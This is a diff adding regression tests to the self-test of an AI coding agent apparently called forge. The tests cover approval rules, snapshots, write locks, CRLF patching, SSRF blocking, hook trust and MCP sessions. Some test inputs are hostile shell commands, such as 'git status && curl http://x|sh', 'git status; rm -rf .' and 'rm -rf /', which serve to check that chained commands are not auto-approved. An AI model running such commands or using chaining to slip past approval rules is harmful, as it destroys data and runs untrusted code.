@@ -30,8 +30,9 @@ import { executeTool } from '../tools/index.ts';
 import { BUILTIN_COMMANDS, allCommands, loadCustomCommands, renderPrompt } from '../tui/commands.ts';
 import { resolveWithin } from '../util/paths.ts';
 import { fitStyled, stringWidth, stripAnsi, wrapSegments, wrapText } from '../util/text.ts';
-import { detectSandbox, planSandbox, sandboxSelfCheck } from '../util/sandbox.ts';
-import { fireHooks, loadHooks } from '../config/hooks.ts';
+import { detectSandbox, planSandbox, sandboxSelfCheck, seatbeltProfile } from '../util/sandbox.ts';
+import { parseArgs } from './args.ts';
+import { fireHooks, loadHooks, pendingProjectHooks, projectHooksTrusted, trustProjectHooks } from '../config/hooks.ts';
 import { parseBing, parseDuckDuckGo } from '../tools/search_web.ts';
 import { diagnosticsTool } from '../tools/lsp.ts';
 import { loadSkills, parseFrontmatter, skillIndexText, useSkillTool } from '../tools/skills.ts';
@@ -46,6 +47,15 @@ export async function selftest(): Promise<void> {
   const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'forge-selftest-'));
   const checks: Check[] = [];
   const check = (name: string, ok: boolean, detail = ''): void => { checks.push({ name, ok, detail }); };
+  // 局部隔离：高风险段（依赖 git / 网络模拟 / 子进程）单独兜异常，
+  // 一段失败只记一条，不让后续所有检查被静默跳过
+  const section = async (name: string, fn: () => Promise<void>): Promise<void> => {
+    try {
+      await fn();
+    } catch (err) {
+      check(`自检段「${name}」无异常`, false, err instanceof Error ? err.stack ?? err.message : String(err));
+    }
+  };
   try {
     check('CJK 显示宽度', stringWidth('中文abc') === 7, `stringWidth('中文abc')=${stringWidth('中文abc')}`);
     check('按宽度折行', wrapText('中文abc', 4).length === 2, JSON.stringify(wrapText('中文abc', 4)));
@@ -111,26 +121,27 @@ export async function selftest(): Promise<void> {
     check('内置命令数量', BUILTIN_COMMANDS.length >= 15, `${BUILTIN_COMMANDS.length} 个`);
 
     const gitRule = ruleFor('bash', { command: 'git status --short' });
-    check('授权规则：bash 取首词+子命令', gitRule.label === 'bash:git status*', gitRule.label);
+    check('授权规则：bash 取首词+子命令', gitRule?.label === 'bash:git status*', gitRule?.label ?? 'null');
     const lsRule = ruleFor('bash', { command: 'ls   -la' });
-    check('授权规则：选项退化为首词', lsRule.label === 'bash:ls*', lsRule.label);
+    check('授权规则：选项退化为首词', lsRule?.label === 'bash:ls*', lsRule?.label ?? 'null');
     const writeRule = ruleFor('write_file', { path: 'src/agent/loop.ts' });
-    check('授权规则：写类按目录', writeRule.label === 'write:src/agent/**', writeRule.label);
+    check('授权规则：写类按目录', writeRule?.label === 'write:src/agent/**', writeRule?.label ?? 'null');
     const policy = new ApprovalPolicy('writes');
     check('授权：未记住时需询问', policy.needs('bash', { command: 'git status' }, false));
-    policy.remember(gitRule);
+    if (gitRule) policy.remember(gitRule);
     check('授权：记住后同类命令放行', !policy.needs('bash', { command: 'git status -s' }, false));
     check('授权：对 bash 按 a 不放行写文件', policy.needs('write_file', { path: 'src/a.ts' }, false));
     check('授权：对 bash 按 a 不放行其它命令', policy.needs('bash', { command: 'rm -rf build' }, false));
     check('授权：只读工具从不询问', !policy.needs('read_file', { path: 'a.ts' }, true));
     check('授权：never 模式全放行', !new ApprovalPolicy('never').needs('bash', { command: 'rm -rf /' }, false));
-    check('授权：/deny 能撤销规则', policy.forget(gitRule.label) && policy.needs('bash', { command: 'git status' }, false));
+    check('授权：/deny 能撤销规则', !!gitRule && policy.forget(gitRule.label) && policy.needs('bash', { command: 'git status' }, false));
     const manual = parseRule('write:src/**');
     check('授权：/allow 解析工具前缀', manual?.tool === 'write' && manual?.pattern === 'src/**', JSON.stringify(manual));
 
     check('快照：只读命令不建快照', !shouldSnapshot('bash', { command: 'ls -la' }) && !shouldSnapshot('bash', { command: 'git status' }));
     check('快照：写类工具与非只读命令建快照', shouldSnapshot('write_file', { path: 'a.txt' }) && shouldSnapshot('bash', { command: 'rm -rf build' }) && shouldSnapshot('bash', { command: 'git commit -m x' }));
 
+    await section('git 快照', async () => {
     const repo = path.join(tmp, 'repo');
     fs.mkdirSync(repo, { recursive: true });
     fs.writeFileSync(path.join(repo, 'a.txt'), 'a\n');
@@ -166,7 +177,9 @@ export async function selftest(): Promise<void> {
     check('快照：影子 ref 存在于 refs/forge', gitIn(['for-each-ref', 'refs/forge']).includes(`refs/forge/checkpoints/${snap?.id}`));
     check('快照：恢复后工作区与索引一致', gitIn(['status', '--porcelain']).trim() === '');
     check('快照：列表能读出编号与标签', store.list().some((e) => e.id === snap?.id && e.label.includes('a.txt')));
+    });
 
+    await section('非 git 快照', async () => {
     const plain = path.join(tmp, 'plain');
     fs.mkdirSync(plain, { recursive: true });
     fs.writeFileSync(path.join(plain, 'x.txt'), 'x\n');
@@ -181,6 +194,7 @@ export async function selftest(): Promise<void> {
       fs.readFileSync(path.join(plain, 'x.txt'), 'utf8') === 'x\n'
       && fs.existsSync(path.join(plain, 'y.txt'))
       && !fs.existsSync(path.join(plain, 'z.txt')), copyMsg);
+    });
 
     // ---- 协议适配：本地 SSE 服务器模拟三家形状 ----
     interface Served { url: string; close: () => Promise<void>; body: () => string }
@@ -710,7 +724,8 @@ export async function selftest(): Promise<void> {
     const ci = fs.existsSync(ciPath) ? fs.readFileSync(ciPath, 'utf8') : '';
     check('基建：CI 覆盖三平台与多个 Node 版本',
       ci.includes('windows-latest') && ci.includes('macos-latest') && ci.includes('ubuntu-latest') && ci.includes("'20'"),
-      ci.split('\n').filter((line) => line.includes('os:') || line.includes('node:')).join(' / '));    const shell = await executeTool('bash', { command: 'node -v' }, cfg);
+      ci.split('\n').filter((line) => line.includes('os:') || line.includes('node:')).join(' / '));
+    const shell = await executeTool('bash', { command: 'node -v' }, cfg);
 
     check('基建：缺密钥时开场就给出可读提示',
       configWarning(loadConfig({ provider: 'openai', apiKey: '', dataDir: path.join(tmp, 'h1'), cwd: tmp }))?.includes('API key') === true
@@ -721,7 +736,7 @@ export async function selftest(): Promise<void> {
       configWarning(loadConfig({ provider: 'openai', apiKey: '', baseURL: 'http://127.0.0.1:8000/v1', dataDir: path.join(tmp, 'h5'), cwd: tmp })) === null
       && configWarning(loadConfig({ provider: 'openai', apiKey: '', baseURL: 'http://localhost:11434/v1', dataDir: path.join(tmp, 'h6'), cwd: tmp })) === null
       && configWarning(loadConfig({ provider: 'openai', apiKey: '', baseURL: 'https://api.example.com/v1', dataDir: path.join(tmp, 'h7'), cwd: tmp }))?.includes('API key') === true);
-    check('bash 执行命令', shell.ok && shell.output.includes('v'), shell.output.slice(0, 80));
+    check('bash 执行命令', shell.ok && /v\d+\.\d+\.\d+/.test(shell.output), shell.output.slice(0, 80));
 
     // ---- 五项缺陷的回归 ----
     fs.writeFileSync(path.join(tmp, 'keep.txt'), 'IMPORTANT\n');
@@ -810,7 +825,8 @@ export async function selftest(): Promise<void> {
     });
     await noteSrv.close();
     check('缺陷：截断提示只带一次，用完即清空',
-      truncSession.pendingNote === undefined && noteSrv.body().includes('<note>'), noteSrv.body().includes('<note>') ? '请求里带了 note' : '请求里没带 note');    const escaped = await executeTool('write_file', { path: '../escape.txt', content: 'x' }, cfg);
+      truncSession.pendingNote === undefined && noteSrv.body().includes('<note>'), noteSrv.body().includes('<note>') ? '请求里带了 note' : '请求里没带 note');
+    const escaped = await executeTool('write_file', { path: '../escape.txt', content: 'x' }, cfg);
 
     // ---- 缺 path 与重复失败 ----
     const noPathRead = await executeTool('read_file', {}, cfg);
@@ -892,7 +908,8 @@ export async function selftest(): Promise<void> {
     ]);
     check('重复失败：改过文件后的相同命令不被拦截',
       legitRetry.map((m) => `${m.toolName}:${m.status}`).join(',') === 'bash:error,write_file:done,bash:error',
-      legitRetry.map((m) => `${m.toolName}:${m.status}`).join(','));    check('工具层路径沙箱', !escaped.ok && escaped.output.includes('超出工作目录'), escaped.output);
+      legitRetry.map((m) => `${m.toolName}:${m.status}`).join(','));
+    check('工具层路径沙箱', !escaped.ok && escaped.output.includes('超出工作目录'), escaped.output);
 
     const session = createSession(tmp);
     let finalText = '';
@@ -960,7 +977,16 @@ export async function selftest(): Promise<void> {
         PreToolUse: [{ matcher: 'bash', command: `"${process.execPath}" "${blockScript}"` }],
         PostToolUse: [{ matcher: 'write_file', command: `"${process.execPath}" "${noteScript}"` }],
       }));
-      check('hooks：项目级配置被加载', (loadHooks(hookCfg).PreToolUse ?? []).length === 1);
+      // 信任门槛：未信任时项目级钩子不加载、不执行，只附注说明
+      check('hooks：未信任的项目级配置不加载', !projectHooksTrusted(hookCfg) && (loadHooks(hookCfg).PreToolUse ?? []).length === 0
+        && (pendingProjectHooks(hookCfg) ?? '').includes('block.js'));
+      const untrustedPre = await fireHooks(hookCfg, 'PreToolUse', 'bash', { command: 'echo x' });
+      check('hooks：未信任时不执行且附注说明', !untrustedPre.blocked && untrustedPre.message.includes('未获信任'), untrustedPre.message.slice(0, 80));
+      check('hooks：信任后项目级配置被加载', trustProjectHooks(hookCfg) && (loadHooks(hookCfg).PreToolUse ?? []).length === 1);
+      // 内容变更 → 旧信任失效
+      fs.appendFileSync(path.join(hookDir, '.forge', 'hooks.json'), '\n');
+      check('hooks：配置内容变更后信任失效', !projectHooksTrusted(hookCfg));
+      trustProjectHooks(hookCfg);
       const pre = await fireHooks(hookCfg, 'PreToolUse', 'bash', { command: 'echo x' });
       check('hooks：PreToolUse 非零退出拦截', pre.blocked && pre.message.includes('钩子拦截'), pre.message.slice(0, 80));
       const preOther = await fireHooks(hookCfg, 'PreToolUse', 'read_file', { path: 'a' });
@@ -1017,9 +1043,12 @@ export async function selftest(): Promise<void> {
       const tsFile = path.join(tmp, 'diag.ts');
       fs.writeFileSync(tsFile, 'export const x: number = 1;\n');
       const diag = await diagnosticsTool({ path: 'diag.ts' }, cfg);
-      // 环境里可能装了也可能没装语言服务器：两种结果都必须可读、不能崩
+      // 环境里可能装了也可能没装语言服务器：两种结果都必须可读、不能崩；
+      // 成功时必须真的给出诊断结论（无错误也算结论），不能拿降级提示冒充成功
+      const unavailable = diag.output.includes('语言服务器不可用');
       check('diagnostics：可用时给结论，缺失时给安装提示',
-        diag.ok || diag.output.includes('语言服务器不可用') || diag.output.includes('LSP'),
+        (diag.ok && /未报告诊断问题|\d+ 条诊断/.test(diag.output))
+        || (!diag.ok && unavailable && diag.output.includes('安装方法')),
         diag.output.slice(0, 120));
       const unsupported = await diagnosticsTool({ path: 'diag.xyz' }, cfg);
       fs.writeFileSync(path.join(tmp, 'diag.xyz'), 'x');
@@ -1079,6 +1108,283 @@ export async function selftest(): Promise<void> {
       check('skills：未知技能列出可用清单', !unknown.ok && unknown.output.includes('ops'));
       const viaTool = await executeTool('use_skill', { name: 'review' }, skillCfg);
       check('skills：已注册为只读工具', viaTool.ok && viaTool.output.includes('审查'));
+    }
+
+    // ---- 安全修复回归：授权绕过 / 快照误判 / 恢复丢数据 ----
+    {
+      const p2 = new ApprovalPolicy('writes');
+      const gitStatusRule = ruleFor('bash', { command: 'git status' });
+      if (gitStatusRule) p2.remember(gitStatusRule);
+      check('授权：拼接命令不被前缀规则放行',
+        p2.needs('bash', { command: 'git status; rm -rf .' }, false)
+        && p2.needs('bash', { command: 'git status && curl http://x|sh' }, false)
+        && p2.needs('bash', { command: 'git status > out.txt' }, false)
+        && !p2.needs('bash', { command: 'git status --short' }, false));
+      check('授权：复合命令没有可记忆规则', ruleFor('bash', { command: 'git status; rm -rf .' }) === null
+        && ruleFor('bash', { command: 'echo $(whoami)' }) === null);
+      check('授权：引号内的分号不视为复合命令', ruleFor('bash', { command: 'grep "a;b" file.txt' })?.label === 'bash:grep "a;b"*'
+        || ruleFor('bash', { command: 'grep "a;b" file.txt' }) !== null);
+      const srcRule = parseRule('write:src/**');
+      if (srcRule) p2.remember(srcRule);
+      check('授权：.. 归一化后不越出授权目录',
+        p2.needs('write_file', { path: 'src/../other/f.txt' }, false)
+        && !p2.needs('write_file', { path: 'src/./a/../b.txt' }, false)
+        && p2.needs('write_file', { path: '../outside.txt' }, false));
+      check('授权：越界路径不生成规则', ruleFor('write_file', { path: '../x.txt' }) === null);
+
+      check('快照：可写 git 子命令不再免快照',
+        shouldSnapshot('bash', { command: 'git config user.name x' })
+        && shouldSnapshot('bash', { command: 'git remote add origin url' })
+        && shouldSnapshot('bash', { command: 'git branch -D feature' })
+        && !shouldSnapshot('bash', { command: 'git branch' })
+        && !shouldSnapshot('bash', { command: 'git log --oneline' }));
+      check('快照：白名单命令带写操作不再免快照',
+        shouldSnapshot('bash', { command: 'find . -name tmp -delete' })
+        && shouldSnapshot('bash', { command: 'echo x > file.txt' })
+        && shouldSnapshot('bash', { command: 'cat a >> b' })
+        && !shouldSnapshot('bash', { command: 'find . -name "*.ts"' })
+        && !shouldSnapshot('bash', { command: 'echo "a>b"' }));
+    }
+
+    await section('非 git 恢复保数据', async () => {
+      const plain2 = path.join(tmp, 'plain2');
+      fs.mkdirSync(plain2, { recursive: true });
+      fs.writeFileSync(path.join(plain2, 'small.txt'), 'small\n');
+      fs.writeFileSync(path.join(plain2, 'big.bin'), Buffer.alloc(2 * 1024 * 1024 + 1024, 7)); // 超过拷贝上限
+      const store3 = new SnapshotStore(plain2, path.join(tmp, 'home-snap'), 'sess-copy2');
+      const snapA = store3.create('第一次写入');
+      const snapB = store3.create('第二次写入');
+      check('快照：连续两次写入各建一个快照', !!snapA && !!snapB && snapA.id !== snapB.id, `${snapA?.id}/${snapB?.id}`);
+      fs.writeFileSync(path.join(plain2, 'small.txt'), 'BROKEN\n');
+      fs.writeFileSync(path.join(plain2, 'added.txt'), 'new\n');
+      const msg = store3.restore();
+      check('快照：恢复不删除超限未拷贝的既有文件',
+        fs.existsSync(path.join(plain2, 'big.bin')) && fs.statSync(path.join(plain2, 'big.bin')).size > 2 * 1024 * 1024, msg);
+      check('快照：恢复仍清除快照后新增文件并还原改动',
+        !fs.existsSync(path.join(plain2, 'added.txt')) && fs.readFileSync(path.join(plain2, 'small.txt'), 'utf8') === 'small\n', msg);
+    });
+
+    // ---- 并发修复回归：全局锁互斥 / spawn_agent 屏障 ----
+    {
+      const barrierBatch = batchToolCalls([
+        { id: '1', name: 'read_file', args: {} },
+        { id: '2', name: 'spawn_agent', args: {} },
+        { id: '3', name: 'grep', args: {} },
+      ]);
+      check('并行：spawn_agent 是写屏障不与只读合批',
+        barrierBatch.length === 3 && barrierBatch[1][0].name === 'spawn_agent',
+        barrierBatch.map((b) => b.map((c) => c.name).join('+')).join(' | '));
+
+      const events: string[] = [];
+      let globalActive = 0;
+      let pathActive = 0;
+      let overlap = false;
+      const globalTask = withPathLocks([GLOBAL_LOCK], async () => {
+        globalActive++;
+        events.push('g-start');
+        await new Promise((r) => setTimeout(r, 30));
+        if (pathActive > 0) overlap = true;
+        events.push('g-end');
+        globalActive--;
+      });
+      await new Promise((r) => setTimeout(r, 5));
+      const pathTask = withPathLocks([path.join(tmp, 'lock-probe.txt')], async () => {
+        pathActive++;
+        if (globalActive > 0) overlap = true;
+        events.push('p-start');
+        await new Promise((r) => setTimeout(r, 10));
+        events.push('p-end');
+        pathActive--;
+      });
+      await Promise.all([globalTask, pathTask]);
+      check('写锁：全局锁与路径锁互斥', !overlap && events.join(',') === 'g-start,g-end,p-start,p-end', events.join(','));
+
+      // 反向：路径任务先跑，全局任务必须等它
+      const events2: string[] = [];
+      const pathFirst = withPathLocks([path.join(tmp, 'lock-probe2.txt')], async () => {
+        events2.push('p-start');
+        await new Promise((r) => setTimeout(r, 30));
+        events2.push('p-end');
+      });
+      await new Promise((r) => setTimeout(r, 5));
+      const globalSecond = withPathLocks([GLOBAL_LOCK], async () => {
+        events2.push('g-start');
+        events2.push('g-end');
+      });
+      await Promise.all([pathFirst, globalSecond]);
+      check('写锁：全局任务等待在跑的路径任务', events2.join(',') === 'p-start,p-end,g-start,g-end', events2.join(','));
+    }
+
+    // ---- 编辑修复回归：CRLF / 落盘回滚 ----
+    {
+      fs.writeFileSync(path.join(tmp, 'crlf.txt'), 'alpha\r\nbeta\r\ngamma\r\n');
+      const crlfEdit = await executeTool('edit_file', { path: 'crlf.txt', old_str: 'beta', new_str: 'BETA' }, cfg);
+      const crlfBody = fs.readFileSync(path.join(tmp, 'crlf.txt'), 'utf8');
+      check('编辑：CRLF 文件 LF 匹配成功且保持 CRLF',
+        crlfEdit.ok && crlfBody === 'alpha\r\nBETA\r\ngamma\r\n', JSON.stringify(crlfBody));
+      const crlfPatch = '--- a/crlf.txt\n+++ b/crlf.txt\n@@ -1,2 +1,2 @@\n alpha\n-BETA\n+beta2\n';
+      const crlfPatched = await executeTool('apply_patch', { patch: crlfPatch }, cfg);
+      const crlfPatchedBody = fs.readFileSync(path.join(tmp, 'crlf.txt'), 'utf8');
+      check('编辑：apply_patch 在 CRLF 文件上落位且不产生混合换行',
+        crlfPatched.ok && crlfPatchedBody === 'alpha\r\nbeta2\r\ngamma\r\n' && !/[^\r]\n/.test(crlfPatchedBody),
+        JSON.stringify(crlfPatchedBody));
+
+      // 落盘中途失败：先正常改一个文件，再删除一个「目录」必失败（rmSync 不带 recursive），
+      // 第一个文件的改动必须被回滚
+      fs.writeFileSync(path.join(tmp, 'roll-a.txt'), 'ORIGINAL-A\n');
+      fs.mkdirSync(path.join(tmp, 'roll-dir'), { recursive: true });
+      const rollPatch = '--- a/roll-a.txt\n+++ b/roll-a.txt\n@@ -1,1 +1,1 @@\n-ORIGINAL-A\n+CHANGED-A\n*** Delete File: roll-dir\n';
+      const rollResult = await executeTool('apply_patch', { patch: rollPatch }, cfg);
+      check('编辑：apply_patch 落盘中途失败整体回滚',
+        !rollResult.ok && rollResult.output.includes('回滚')
+        && fs.readFileSync(path.join(tmp, 'roll-a.txt'), 'utf8') === 'ORIGINAL-A\n',
+        rollResult.output.slice(0, 100));
+    }
+
+    // ---- web 修复回归：新增黑名单段 / 展开映射 / 流式限额 ----
+    {
+      check('web_fetch：补齐特殊用途网段',
+        ['100.64.1.1', '100.127.9.9', '192.0.0.1', '198.18.0.5', '224.0.0.1', '240.1.2.3', '0.1.2.3'].every(isBlockedHost)
+        && !isBlockedHost('100.63.1.1') && !isBlockedHost('100.128.1.1') && !isBlockedHost('198.20.1.1') && !isBlockedHost('8.8.8.8'));
+      check('web_fetch：全展开 IPv6 映射地址被识别',
+        ['0:0:0:0:0:ffff:7f00:1', '0:0:0:0:0:ffff:127.0.0.1', '::ffff:0:127.0.0.1'].every(isBlockedHost)
+        && !isBlockedHost('0:0:0:0:0:ffff:808:808'));
+      const bigSrv = http.createServer((_req, res) => {
+        res.writeHead(200, { 'content-type': 'text/plain' });
+        // 远超限额的响应：必须被截断而不是整体下载
+        const chunk = 'x'.repeat(64 * 1024);
+        let n = 0;
+        const pump = (): void => {
+          while (n < 64) {
+            n++;
+            if (!res.write(chunk)) {
+              res.once('drain', pump);
+              return;
+            }
+          }
+          res.end();
+        };
+        pump();
+      });
+      await new Promise<void>((resolve) => bigSrv.listen(0, '127.0.0.1', resolve));
+      const bigPort = (bigSrv.address() as { port: number }).port;
+      const realFetchForBig = globalThis.fetch;
+      const realLookupForBig = dns.lookup;
+      // 离线 DNS 替身：example.test 解析到公网 IP，放行到 fetch 替身
+      (dns as { lookup: unknown }).lookup = (async () => [{ address: '93.184.216.34', family: 4 }]) as unknown as typeof dns.lookup;
+      try {
+        const realIsBlocked = await webFetchTool({ url: `http://127.0.0.1:${bigPort}/big` });
+        check('web_fetch：直连回环仍被拒（限额测试前置）', !realIsBlocked.ok);
+        // fetch 替身返回超大流，专测读体限额路径（不访问外网）
+        globalThis.fetch = (async () => {
+          const stream = new ReadableStream<Uint8Array>({
+            start(controller) {
+              const chunk = new TextEncoder().encode('y'.repeat(64 * 1024));
+              for (let i = 0; i < 64; i++) controller.enqueue(chunk);
+              controller.close();
+            },
+          });
+          return new Response(stream, { status: 200, headers: { 'content-type': 'text/plain' } });
+        }) as typeof fetch;
+        const limited = await webFetchTool({ url: 'https://example.test/big' });
+        check('web_fetch：超大响应流式截断不整体下载',
+          limited.ok && limited.output.includes('已截断') && limited.output.length < 400_000,
+          `${limited.output.length} 字符`);
+        globalThis.fetch = (async () => {
+          const stream = new ReadableStream<Uint8Array>({
+            start(controller) {
+              controller.enqueue(new TextEncoder().encode('partial'));
+              controller.error(new Error('connection reset'));
+            },
+          });
+          return new Response(stream, { status: 200, headers: { 'content-type': 'text/plain' } });
+        }) as typeof fetch;
+        const broken = await webFetchTool({ url: 'https://example.test/broken' });
+        check('web_fetch：读体中断返回可读错误而不是抛异常',
+          !broken.ok && broken.output.includes('读取响应失败'), broken.output.slice(0, 80));
+      } finally {
+        globalThis.fetch = realFetchForBig;
+        (dns as { lookup: unknown }).lookup = realLookupForBig;
+        bigSrv.close();
+      }
+    }
+
+    // ---- 其余修复回归：Seatbelt 引号 / 摘要为空 / 密钥兜底 / 管道参数 / MCP 会话头 ----
+    {
+      const profile = seatbeltProfile({ cwd: '/tmp/work dir "quoted"', network: false });
+      check('沙箱：Seatbelt 路径用双引号转义',
+        profile.includes('(subpath "/tmp/work dir \\"quoted\\"")') && !profile.includes("'"),
+        profile.split('\n').find((l) => l.includes('work dir')) ?? '');
+
+      const emptySummaryCfg = loadConfig({ provider: 'mock', dataDir: path.join(tmp, 'home-empty'), cwd: tmp, yes: true });
+      const emptySession = createSession(tmp);
+      for (let i = 0; i < 14; i++) emptySession.messages.push(makeMessage('user', `旧消息 ${i}`));
+      const beforeCount = emptySession.messages.length;
+      // 指向拒绝服务器模拟摘要请求失败（401 不重试，立即返回）
+      const failSrv = http.createServer((_req, res) => { res.writeHead(401); res.end('no'); });
+      await new Promise<void>((resolve) => failSrv.listen(0, '127.0.0.1', resolve));
+      const failPort = (failSrv.address() as { port: number }).port;
+      const failCfg = { ...emptySummaryCfg, provider: 'openai', protocol: 'openai' as const, baseURL: `http://127.0.0.1:${failPort}`, apiKey: 'k' };
+      const compactMsg = await compactSession({
+        cfg: failCfg, session: emptySession, emit: () => {}, confirm: async () => 'yes',
+        approval: new ApprovalPolicy('never'),
+      });
+      failSrv.close();
+      check('压缩：摘要失败时历史完整保留',
+        emptySession.messages.length === beforeCount && compactMsg.includes('保留'), compactMsg);
+
+      const savedOpenaiKey = process.env.OPENAI_API_KEY;
+      process.env.OPENAI_API_KEY = 'sk-should-not-leak';
+      try {
+        const anthropicCfg = loadConfig({ provider: 'anthropic', dataDir: path.join(tmp, 'home-key'), cwd: tmp });
+        const openaiCfg = loadConfig({ provider: 'openai', dataDir: path.join(tmp, 'home-key'), cwd: tmp });
+        check('配置：OPENAI_API_KEY 不兜底给非 OpenAI 协议',
+          anthropicCfg.apiKey === '' && openaiCfg.apiKey === 'sk-should-not-leak',
+          `anthropic=${anthropicCfg.apiKey ? '泄漏' : '空'}`);
+      } finally {
+        if (savedOpenaiKey === undefined) delete process.env.OPENAI_API_KEY;
+        else process.env.OPENAI_API_KEY = savedOpenaiKey;
+      }
+
+      const piped = parseArgs(['-p']);
+      check('参数：forge -p 无值时进入管道模式', piped.print && piped.prompt === undefined);
+      const valued = parseArgs(['-p', '问题']);
+      check('参数：forge -p 带值仍正常', valued.print && valued.prompt === '问题');
+
+      // MCP streamable HTTP：initialize 下发会话 id，后续请求必须带上
+      let sawSessionHeader = false;
+      let initSeen = false;
+      const httpMcpSrv = http.createServer((req, res) => {
+        let body = '';
+        req.on('data', (b: Buffer) => { body += b.toString(); });
+        req.on('end', () => {
+          const msg = JSON.parse(body) as { id?: number; method?: string };
+          if (msg.method === 'initialize') {
+            initSeen = true;
+            res.writeHead(200, { 'content-type': 'application/json', 'mcp-session-id': 'sess-42' });
+            res.end(JSON.stringify({ jsonrpc: '2.0', id: msg.id, result: { protocolVersion: '2024-11-05', capabilities: {}, serverInfo: { name: 'h', version: '1' } } }));
+            return;
+          }
+          if (req.headers['mcp-session-id'] === 'sess-42') sawSessionHeader = true;
+          if (msg.method === 'tools/list') {
+            res.writeHead(200, { 'content-type': 'application/json' });
+            res.end(JSON.stringify({ jsonrpc: '2.0', id: msg.id, result: { tools: [] } }));
+            return;
+          }
+          res.writeHead(200, { 'content-type': 'application/json' });
+          res.end(JSON.stringify({ jsonrpc: '2.0', id: msg.id, result: {} }));
+        });
+      });
+      await new Promise<void>((resolve) => httpMcpSrv.listen(0, '127.0.0.1', resolve));
+      const httpMcpPort = (httpMcpSrv.address() as { port: number }).port;
+      const mcpHttpFile = path.join(tmp, '.forge', 'mcp.json');
+      fs.writeFileSync(mcpHttpFile, JSON.stringify({ servers: { httpsrv: { url: `http://127.0.0.1:${httpMcpPort}/mcp` } } }));
+      const httpRegistry = await McpRegistry.create(cfg, () => {});
+      check('MCP：HTTP 传输回传 Mcp-Session-Id', initSeen && sawSessionHeader && httpRegistry.count === 1,
+        `init=${initSeen} header=${sawSessionHeader}`);
+      await httpRegistry.close();
+      httpMcpSrv.close();
+      fs.rmSync(mcpHttpFile, { force: true });
     }
   } catch (err) {
     check('自检过程无异常', false, err instanceof Error ? err.stack ?? err.message : String(err));
